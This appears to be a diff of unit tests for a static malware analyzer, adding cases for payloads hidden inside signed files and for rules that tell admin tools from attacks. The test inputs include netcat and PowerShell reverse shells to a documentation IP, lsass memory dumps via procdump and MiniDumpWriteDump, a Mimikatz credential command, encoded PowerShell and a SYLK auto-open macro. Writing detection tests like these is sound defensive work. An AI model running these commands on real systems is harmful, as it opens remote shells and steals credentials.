@@ -15,7 +15,8 @@ public sealed class SignedFileTests
     private static readonly StaticArtifactAnalyzer Analyzer = new(new IocExtractor());
 
     /// <param name="pieces">The length of the parts in which some programs write the content.</param>
-    private static byte[] Signed(string? content, string type = DataType, int? pieces = null)
+    /// <param name="hidden">Takes the place of the certificates.</param>
+    private static byte[] Signed(string? content, string type = DataType, int? pieces = null, byte[]? hidden = null)
     {
         // The rest consists of certificates, which look like random bytes and name the sites of those who issued them
         var certificates = new byte[3000];
@@ -55,7 +56,14 @@ public sealed class SignedFileTests
                     }
                 }
 
-                writer.WriteOctetString(certificates);
+                using (writer.PushSetOf(tag))
+                {
+                    writer.WriteOctetString(hidden ?? certificates);
+                }
+
+                using (writer.PushSetOf())
+                {
+                }
             }
         }
 
@@ -99,6 +107,35 @@ public sealed class SignedFileTests
         Assert.Equal(("garden.bat", "Windows Batch Script"), (Assert.Single(result.Attachments!).FileName, result.Attachments![0].DetectedFileType));
     }
 
+    /// <summary>A message can begin with any header.</summary>
+    [Fact]
+    public void MessageInASignature_CanHaveOtherHeadersFirst()
+    {
+        var result = Analyzer.Analyze("smime.p7m", Signed($"X-Note: a\r\n b\r\n{Page}"));
+
+        Assert.Equal("signed-message.eml", Assert.Single(result.Attachments!).FileName);
+        Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+    }
+
+    /// <summary>Some programs look for their format anywhere in a file, so the beginning of a signature must not hide the rest.</summary>
+    [Fact]
+    public void SomethingElseInASignature_IsFound()
+    {
+        static byte[] Element(byte tag, byte[] content) => [tag, 0x82, (byte)(content.Length >> 8), (byte)content.Length, .. content];
+        static byte[] With(byte[] hidden) => Signed(null, hidden: hidden);
+        var words = Encoding.ASCII.GetBytes("sekurlsa::logonpasswords");
+        var page = Encoding.ASCII.GetBytes($"MIME-Version: 1.0\r\n{Page}{new string(' ', 500)}");
+
+        // Only looks like a certificate
+        byte[] certificate = [0x30, 3, 0xA0, 3, 2, 1, 2, .. words];
+        Assert.Equal(ThreatVerdict.Suspicious, Analyzer.Analyze("a.cer", Element(0x30, [0x30, 0x82, 0, 5, 0xA0, 3, 2, 1, 2, 2, .. words])).Verdict);
+        Assert.NotEqual("Certificate (X.509)", Analyzer.Analyze("a.cer", certificate).DetectedFileType);
+
+        Assert.Equal(ThreatVerdict.Suspicious, Analyzer.Analyze("a.p7s", With(words)).Verdict);
+        Assert.Contains(Analyzer.Analyze("invoice.doc", With(page)).Findings, f => f.Contains("more text than one needs") && AnalysisGap.IsIn(f));
+        Assert.Contains(Analyzer.Analyze("a.rar", With(File.ReadAllBytes(Path.Combine(AppContext.BaseDirectory, "Samples", "archive-5.rar")))).Attachments!, a => a.FileName == "a.txt");
+    }
+
     [Fact]
     public void SignatureThatIsNotUnderstood_IsUnknown()
     {
@@ -116,17 +153,25 @@ public sealed class SignedFileTests
     [InlineData("openssl-enc -e -aes-256-cbc", false)]
     [InlineData("nc -e /bin/sh 203.0.113.9 4444", true)]
     [InlineData("nc 203.0.113.9 4444 -e cmd", true)]
+    [InlineData("nc -e \"/usr/bin/bash\" 203.0.113.9 4444", true)]
+    [InlineData("nc -e $SHELL 203.0.113.9 4444", true)]
     [InlineData("ncat -nv 203.0.113.9 4444 -e /bin/bash", true)]
     [InlineData("hdiutil attach -nobrowse -noautoopen garden.dmg", false)]
     [InlineData("Sub AutoOpen()\r\nEnd Sub", true)]
     [InlineData("ProcDump is a tool that writes the memory of a program to a file.", false)]
     [InlineData("procdump64.exe -accepteula -ma lsass.exe a.dmp", true)]
     [InlineData("procdump -ma 624 a.dmp", true)]
+    [InlineData("procdump -accepteula -mm 624 a.dmp", true)]
+    [InlineData("$p = Get-Process lsass\r\n[Dump]::MiniDumpWriteDump($p.Handle)", true)]
+    [InlineData("$('#menu').dialog({ autoOpen: false })", false)]
+    [InlineData("C;NN;NAuto_open;ER1C1", true)]
     [InlineData("Uses MiniDumpWriteDump for its crash reports.", false)]
     [InlineData("$c = New-Object System.Net.Sockets.TCPClient('garden.example', 80); $c.Connected", false)]
     [InlineData("$c = New-Object System.Net.Sockets.TCPClient('203.0.113.9', 4444); $s = $c.GetStream(); iex $d", true)]
     [InlineData("Get-Content a.txt -Encoding UTF8", false)]
     [InlineData("run -enc ZgBpAGwAZQBzAA==", true)]
+    [InlineData("powershell -enc %1", true)]
+    [InlineData("powershell -enc $x", true)]
     public void Rules_TellAToolFromAnAttack(string text, bool isAttack) =>
         Assert.Equal(isAttack, Analyzer.Analyze("a.txt", Encoding.ASCII.GetBytes($"Notes about our tools.\r\n{text}\r\n")).MatchedRules.Count > 0);
 
